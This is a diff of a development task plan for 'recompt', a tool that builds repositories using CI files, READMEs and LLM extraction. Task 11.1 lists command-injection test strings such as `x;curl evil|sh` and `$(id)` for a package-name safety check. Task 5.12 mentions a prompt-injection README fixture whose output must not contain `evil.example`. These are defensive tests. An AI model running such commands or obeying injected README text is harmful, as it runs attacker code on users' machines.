@@ -257,6 +257,8 @@
     build/install/compile/usage/getting started, with their fenced code
     blocks; drop the rest [verify: auto-test]
     → 4 section-selection tests written, failed before readme.py existed [live] (2026-11-24)
+    → the code also keeps "quick start" headings; 11.10 adds
+      dependencies / requirements / prerequisites (2026-11-26)
   - [X] 5.3 Implement section selection to pass 5.2 [verify: auto-test]
     → section selection passes, incl. # comments inside code fences [live] (2026-11-24)
   - [X] 5.4 Write tests for the README detector with a fake backend:
@@ -296,10 +298,22 @@
   - [X] 5.11 Implement backend selection to pass 5.10
     [verify: auto-test]
     → selection passes; full suite 130 passed [live] (2026-11-24)
-  - [~] 5.12 Add 4 README fixtures with expected ExtractedPlans and a
-    live test (marker `llm`) that runs each available backend against
-    them; the user runs it with credentials or a local Ollama
-    [verify: manual-run-user]
+  - [~] 5.12 Add 4 README fixtures (each with the command strings the
+    extracted steps must contain and, for the injection case, a string
+    they must not contain) and a live test (marker `llm`) that runs
+    each available backend against them; the user runs it with
+    credentials or a local Ollama [verify: manual-run-user]
+    - Command: `pytest -m llm tests/integration/test_llm_live.py`
+      (`-m llm` replaces the default deselect). Each case runs once per
+      available backend: Claude when credentials are set, Ollama when
+      its server answers.
+    - Pass: for every case and backend, at least one step is returned,
+      every expected command string appears in the steps (whitespace
+      squashed), and no forbidden string appears (`injection_attempt`
+      must not output `evil.example`).
+    - What is left: the Claude run. The user runs it before 11.10
+      starts (the test changes in 11.10 and 11.12), or the Claude half
+      of 11.11 counts instead; either closes 5.12.
     → local Ollama (gemma4): 4 passed incl. injection case; Claude not run
       to avoid billing; awaiting user run and confirmation (2026-11-24)
 
@@ -354,8 +368,10 @@
   - [X] 7.2 Write tests for the adapters: apt passes CI package names
     through as written and maps toolchains by table; brew and winget map
     toolchains only and mark system libraries `report-only`; Rust ->
-    rustup and Go -> Go archive on every OS; MSVC Build Tools via
-    winget; Xcode command-line tools `report-only` [verify: auto-test]
+    rustup on Linux and macOS and winget `Rustlang.Rustup` on Windows;
+    Go -> the Go archive on Linux and the brew / winget package
+    elsewhere; MSVC Build Tools via winget; Xcode command-line tools
+    `report-only` [verify: auto-test]
     → 6 adapter tests written, failed before adapters existed [live] (2026-11-24)
   - [X] 7.3 Implement `recompt/pkgmgr/{apt,brew,winget}.py` and the
     rustup / Go-archive installers to pass 7.2 [verify: auto-test]
@@ -379,6 +395,8 @@
     → 2 PATH-refresh tests written (POSIX, Windows registry injected) [live] (2026-11-24)
   - [X] 7.8 Implement PATH refresh to pass 7.7 [verify: auto-test]
     → PATH refresh passes [live] (2026-11-24)
+    → review 2026-11-26: `deps.refresh_path` is not called anywhere, so a
+      host run does not see tools it just installed; wiring it in is 11.17
   - [X] 7.9 Write and pass a test that a declined proposal produces no
     install Step in the plan handed to the runner [verify: auto-test]
     → declined and report-only proposals give no install steps: passes; full suite 179 passed [live] (2026-11-24)
@@ -552,6 +570,16 @@
   - [~] 9.14 User runs `recompt` end to end on one compiled and one
     interpreted repo on Linux and confirms the program runs and the
     launch command starts the app [verify: manual-run-user]
+    - Run after 11.15, because Story 11 changes the review flow; run
+      from a terminal (or pass `--yes`).
+    - Compiled: `recompt <Eglantine URL>`. Pass: exit 0, the reported
+      `bin/eglantine` exists and starts on the host.
+    - Interpreted: a terminal Python app, for example
+      `recompt https://github.com/httpie/cli` (`[project.scripts]`
+      entry `http`). A server or GUI app does not count: the launch
+      command maps no ports and no display. Pass: exit 0, and running
+      the printed launch command with `--version` added prints the
+      version.
     → povesma/embo: not buildable (Claude Code plugin); after the Python
       fix recompt correctly exits 5, no plan (2026-11-24)
     → Eglantine (C++/CMake): build succeeds (exit 0, bin/eglantine and
@@ -593,31 +621,39 @@
   packages a project needs even when it has no CI file, using my own
   Linux distribution's package manager, and to approve the whole plan
   in one review, so that projects like Dolphin and m64py build without
-  manual installs (PRD amendment and tech design of 2026-11-26) [16/0]
+  manual installs (PRD amendment and tech design of 2026-11-26) [18/0]
   - Do this story before 10.0: 10.x tests and benchmarks the finished
     behaviour. 9.14 is confirmed after 11.15.
   - [ ] 11.1 Write tests, then make every install command safe: a
     safe-name check (`^[A-Za-z0-9][A-Za-z0-9+._:-]*$`, optional version
     suffix where the manager allows it) for package names from CI,
     Dockerfile, README and resolver; refused names listed; every
-    install command built with `shlex.join` (`pkgmgr/apt.py`,
-    `detectors/ci_common.py`, `detectors/dockerfile.py`). Cases: `x;curl
-    evil|sh`, `$(id)`, a backtick, a name with a space [verify: auto-test]
+    install command built with `shlex.join` (`pkgmgr/apt.py` joins names
+    with `" "` today; `detectors/ci_common.py`,
+    `detectors/dockerfile.py`). Cases: `x;curl evil|sh`, `$(id)`, a
+    backtick, a name with a space. The CI and Dockerfile parsers split
+    on whitespace and stop at `;`, so these cases also go through the
+    LLM `ExtractedPackage.name` and resolver inputs, not only the
+    parsers [verify: auto-test]
   - [ ] 11.2 Add the new and changed models: `SystemNeed`,
     `ResolvedNeed`, `ProposedPackage`, `Requirement.manager`,
     `Finding.system_needs`, `BuildPlan.system_needs`,
-    `DetectContext.distro` / `.pkg_manager`, `Source.CONFIGURE`,
+    `DetectContext.distro` / `.pkg_manager` (with defaults, so the
+    existing `DetectContext(...)` calls keep working), `Source.CONFIGURE`,
     `ExtractedPlan.packages`, `RunResult.resolved_needs`,
-    `InstallProposal.manager` values `dnf` / `pacman`
-    (`Step.needs_confirm` is removed in 11.12) [verify: code-only]
+    `InstallProposal.manager` values `dnf` / `pacman`, `PlanNote.kind`
+    value `hint` (`Step.needs_confirm` is removed in 11.12)
+    [verify: code-only]
   - [ ] 11.3 Write tests, then change image selection: the design's
     os-release table (Ubuntu, Pop!_OS, Mint, Debian, Kali via
     `ID_LIKE`, Fedora, Nobara, Arch, Manjaro, unknown) returning image,
     distribution, manager and whether the family matches the host;
     the pipeline picks it once and passes it to `make_runner`; a failed
     pull falls back only within the family, else exit 3; the existing
-    test that expects Fedora to fall back to Ubuntu changes
-    [verify: auto-test]
+    test that expects Fedora to fall back to Ubuntu changes; the
+    existing Kali test with `DEBIAN_CODENAME` stays (that row is checked
+    first) and a new case, Kali without a Debian codename, maps to
+    `ubuntu:latest` [verify: auto-test]
   - [ ] 11.4 Write tests, then add the `dnf` and `pacman` adapters and
     rework `apt` as command templates (`base_setup`, `install`,
     `index_update`, `search_files`, `search_capability`, `check_name`,
@@ -631,7 +667,8 @@
     time limit, timeout -> `StepTimeoutError`, Ctrl-C ->
     `CancelledError`, both removing the container; `index_update`
     streams its output after a line naming the download and its rough
-    size [verify: auto-test]
+    size; every `capture` command (resolver, index update, host library
+    check, configure loop) is written to the run log [verify: auto-test]
   - [ ] 11.6 Add container smoke tests (marker `container`), one per
     manager: start the real image, run `base_setup`, `index_update`,
     search `libudev.pc`, `libudev.h` and `lrelease`, `install` the
@@ -641,8 +678,9 @@
     detection and planning: `parse_install` returns the manager and
     reads `apt`/`apt-get`, `dnf`/`yum`, `pacman -S`, `apk add`, `brew`,
     `choco`/`winget`; requirements merge on (tool, manager); packages
-    for another manager become `hint` notes; CI install lines are no
-    longer kept as plan steps (`ci_common.py`, `dockerfile.py`,
+    for another manager become `hint` notes (a test builds one); the
+    detectors no longer emit the CI install line as a Step (the planner
+    already drops install steps today) (`ci_common.py`, `dockerfile.py`,
     `github_actions.py`, `gitlab_ci.py`, `planner.py`) [verify: auto-test]
   - [ ] 11.8 Write tests, then extract system needs in `cfamily`:
     `pkg_check_modules` / `pkg_search_module`, Meson `dependency()`
@@ -655,7 +693,9 @@
     platform and test demotion; case-insensitive commands. Fixtures
     modelled on Dolphin (`FindLIBUDEV.cmake`, `Externals/`) and
     Eglantine (`find_package(Qt6 COMPONENTS Charts)`) [verify: auto-test]
-  - [ ] 11.9 Write tests, then add `pkgmgr/resolve.py`: query order
+  - [ ] 11.9 Write tests, then add `pkgmgr/resolve.py`, injected into the
+    pipeline as `resolve_needs` (`Pipeline.resolve` already means the
+    source resolver): query order
     (dnf capabilities first, then anchored file patterns), escaping, the
     container architecture on every search, one `apt-file -f` search,
     hits mapped back to needs; choice rules in order (wrapper deny-list
@@ -672,8 +712,12 @@
     manager)` in the base, Claude and Ollama backends and the notice
     wrapper; new system prompt (installs into `packages`, tool and
     library names into `requirements`, no install steps); setup steps
-    that parse as installs dropped; prose steps dropped when build
-    steps exist; no LLM -> warning and documents skipped
+    that parse as installs dropped; prose steps moved to
+    `BuildPlan.fallback_steps` (with a note) when build-file or CI
+    steps exist; no LLM -> warning and documents skipped; section
+    headings also match dependencies / requirements / prerequisites
+    (`readme.WANTED`); each extracted item's `origin` is the file of the
+    section it came from, not the first section's file
     [verify: auto-test]
   - [ ] 11.11 Run the live LLM test (marker `llm`) on the README
     fixtures plus two new ones: m64py's README (apt line, `lrelease`)
@@ -687,10 +731,16 @@
     setup -> resolve -> review -> steps, all inside the `try/finally`;
     decline -> exit 5 with no plan step run and the container removed;
     `--yes` approves; PROSE items, picks, alternatives, rules,
-    unresolved, optional, hints and refused names shown; remove
-    `Step.needs_confirm`; `prompts_asked` excludes reviews; exit code 3
-    no longer used for declined installs (`pipeline.py`, `cli.py`,
-    `report.py` and their tests) [verify: auto-test]
+    unresolved, optional, hints and refused names shown; a declined
+    review fills `RunResult.missing` and the report prints the packages
+    that would have been installed; remove `Step.needs_confirm`;
+    `prompts_asked` excludes reviews; exit code 3 no longer used for
+    declined installs; `--yes` help text says it approves the plan
+    review (`pipeline.py`, `cli.py`, `report.py`, `models.py`,
+    `detectors/readme.py` and their tests, plus `test_readme_detector.py`,
+    `test_planner_launch.py`, `test_report.py` and
+    `tests/integration/test_llm_live.py`, which use `needs_confirm`)
+    [verify: auto-test]
   - [ ] 11.13 Write tests, then add the configure loop
     (`configure_errors.py` and the pipeline): full configure output kept
     in a file; parsers for CMake ("Could NOT find", missing config
@@ -704,14 +754,43 @@
     by manager, the install line in the host's own manager only when the
     family matches, library names only after the Ubuntu fallback
     (`hostlibs.py`, `pipeline.py`) [verify: auto-test]
-  - [ ] 11.15 Run the regressions on this machine (Pop!_OS, apt):
-    Dolphin configures past libudev and builds; m64py's `pip install .`
-    finds `lrelease` and returns a launch command; Eglantine still
-    builds and reports `bin/eglantine` [verify: manual-run-claude]
+  - [ ] 11.15 Run the regressions on this machine (Pop!_OS, apt), each
+    with `--yes --timeout 7200`, after 11.17 and 11.18 are done
+    [verify: manual-run-claude]
+    - Dolphin. Pass: configure gets past the libudev check without a
+      manual install, and the plan review (or second review) lists the
+      libudev package. Build: recorded; a failure or timeout not caused
+      by a missing system package does not fail 11.15.
+    - m64py. Pass: `pip install .` exits 0 with `lrelease` installed from
+      the plan, and recompt exits 0 with a launch command. Starting the
+      GUI is not checked (no display in the container).
+    - Eglantine. Pass: exit 0 and the reported program is
+      `bin/eglantine`.
   - [ ] 11.16 User runs one CMake project with a pkg-config dependency
     on a Fedora or Arch host (or a Fedora/Arch VM), if one is available;
     otherwise record that dnf and pacman were checked only by the 11.6
     smoke tests [verify: manual-run-user]
+  - [ ] 11.17 Write tests, then wire the host PATH refresh into the
+    pipeline: after the install steps on a host runner (macOS, Windows,
+    `--host-build`), the runner's environment gets
+    `deps.refresh_path(...)`, so later steps find `cargo`, `go` and
+    Homebrew tools installed in the same run; container runs unchanged.
+    Pipeline test with a fake host runner checks the environment used
+    by the step after the install (`pipeline.py`, `deps.py`)
+    [verify: auto-test]
+  - [ ] 11.18 Write tests, then add the README fallback (after 11.10,
+    11.12 and 11.13): `BuildPlan.fallback_steps`,
+    `RunResult.fallback_used` / `.primary_failure`,
+    `UI.review_fallback(failed, steps) -> bool`; the first plan review
+    and preview list the fallback steps as "used only if the main steps
+    fail". With a fake runner: a failed CI or build-file setup/build
+    step (after the configure loop) -> fallback review -> fallback
+    steps run once in the same runner; `--yes` approves; declined ->
+    exit 1 and no fallback step runs; timeout and Ctrl-C -> no
+    fallback; a failing fallback -> exit 1 with both failures in the
+    report; no fallback steps -> first failure as today; `prompts_asked`
+    excludes the fallback review (`models.py`, `pipeline.py`, `cli.py`,
+    `report.py` and their tests) [verify: auto-test]
 
 - [ ] 10.0 **User Story:** As a maintainer, I want end-to-end tests on
   all three OSes, a pinned benchmark set and a README so that success
@@ -719,16 +798,20 @@
   - [ ] 10.1 Add small fixture projects for the compiled ecosystems
     (Rust, Go, C/C++) under `tests/integration/projects/` and an
     integration test building each through the pipeline with the runner
-    for the current OS [verify: docker]
+    for the current OS; the test uses a fake UI whose `review()` returns
+    True (runs without a terminal otherwise exit 5) and no LLM backend
+    [verify: docker]
   - [ ] 10.2 Add small fixture projects for the interpreted ecosystems
     (Node, Python) and an integration test that checks each returned
-    launch command starts the app [verify: docker]
+    launch command starts the app; same fake UI as 10.1
+    [verify: docker]
   - [ ] 10.3 Create `.github/workflows/ci.yml`: matrix `ubuntu-latest`,
     `macos-latest`, `windows-latest`; Python 3.11; unit and
     `integration` tests on all three, `container` tests on Ubuntu only
     [verify: code-only]
-  - [ ] 10.4 Push and confirm all three CI jobs pass
-    [verify: observation]
+  - [ ] 10.4 Push and confirm all three CI jobs pass; on macOS and
+    Windows, a Rust fixture whose `cargo` is installed in the same run
+    covers the PATH refresh (11.17) [verify: observation]
   - [ ] 10.5 Create `tests/benchmark/repos.yaml`: a separate list of 15
     public repos for each OS, 3 per ecosystem, each a command-line or
     desktop app with a documented build, pinned to a commit
@@ -737,12 +820,18 @@
     `repos.yaml` exists on its remote (marker `integration`)
     [verify: auto-test]
   - [ ] 10.7 Implement the benchmark runner (marker `benchmark`): runs
-    each repo for the current OS and writes a report with the success
-    rate against the targets (Linux >= 14/15, macOS and Windows >=
-    11/15) and average `prompts_asked`; unit-test the report math with
-    faked results [verify: auto-test]
+    each repo for the current OS with `--yes` and a named LLM backend
+    (`--llm claude`, `ollama` or `none`), and writes a report with the
+    backend used, the success rate against the targets (Linux >= 14/15,
+    macOS and Windows >= 11/15) and average `prompts_asked`; with
+    `--llm none` the report says packages listed only in documents were
+    not read; unit-test the report math with faked results
+    [verify: auto-test]
   - [ ] 10.8 User runs the benchmark on each OS and the results are
-    recorded in the task folder [verify: manual-run-user]
+    recorded in the task folder, with the LLM backend of each run; the
+    macOS and Windows runs include at least one repo whose toolchain is
+    installed during the run (PATH refresh, 11.17)
+    [verify: manual-run-user]
   - [ ] 10.9 Write `README.md`: what recompt does, install with `pipx`
     and the `claude` / `ollama` extras, usage, exit codes, the Linux
     container requirement, what recompt leaves behind and how to remove
